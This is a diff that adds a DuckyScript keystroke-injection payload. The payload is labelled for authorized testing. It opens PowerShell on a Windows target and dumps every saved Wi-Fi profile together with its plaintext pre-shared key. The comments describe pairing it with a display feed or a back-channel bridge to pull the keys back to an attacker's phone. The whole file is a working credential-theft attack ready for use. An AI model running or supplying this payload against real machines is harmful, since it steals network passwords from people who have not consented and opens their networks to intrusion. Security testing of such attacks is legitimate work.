@@ -1,0 +1,14 @@
+REM ============================================================
+REM  Windows saved Wi-Fi key dump (authorized testing only)
+REM ============================================================
+REM  Opens PowerShell and lists all saved wireless profiles with
+REM  their plaintext pre-shared keys. Output stays on the target
+REM  screen — pair with start_display_feed.ducky or the
+REM  back-channel bridge to pull it back to the phone.
+
+DEFAULTDELAY 60
+
+GUI r
+DELAY 700
+STRING powershell -NoExit -Command "netsh wlan show profile | Select-String 'All User Profile' | % { $_.ToString().Split(':')[1].Trim() } | % { Write-Host ('=== ' + $_ + ' ==='); netsh wlan show profile name=$_ key=clear | Select-String 'Key Content' }"
+ENTER
